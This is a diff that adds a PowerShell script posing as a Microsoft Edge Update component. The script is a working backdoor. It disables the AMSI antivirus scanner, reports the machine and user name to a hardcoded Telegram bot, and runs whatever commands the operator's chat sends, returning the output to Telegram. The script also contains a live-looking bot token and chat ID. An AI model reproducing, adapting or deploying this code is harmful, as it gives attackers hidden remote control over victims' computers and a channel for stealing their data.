@@ -1,0 +1,21 @@
+$t='9168329703:AAHGI_s-inMnNNnr_1i_3WxdtuDMA5CkfRM';$c='8850750237'
+$ErrorActionPreference=$ProgressPreference='SilentlyContinue'
+$CU="$env:SystemRoot\System32\curl.exe";$TG='https://api.telegram'+'.org/bot'
+$mx=New-Object Threading.Mutex($false,'EdgeUpd9');if(-not $mx.WaitOne(0)){exit}
+$d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
+$o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');$a.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$t/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 300}}
+T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
+while($true){
+  $r=&$CU -s --max-time 30 "$TG$t/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
+  foreach($u in (($r|ConvertFrom-Json).result)){
+    $off=$u.update_id+1;$off|Set-Content $o
+    if("$($u.message.chat.id)" -ne "$c"){continue}
+    $x=$u.message.text;if(-not $x){continue}
+    $y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
+    if(-not $y){$y='(sin salida)'}
+    T $y
+  }
+  Start-Sleep (Get-Random -Min 25 -Max 70)
+}
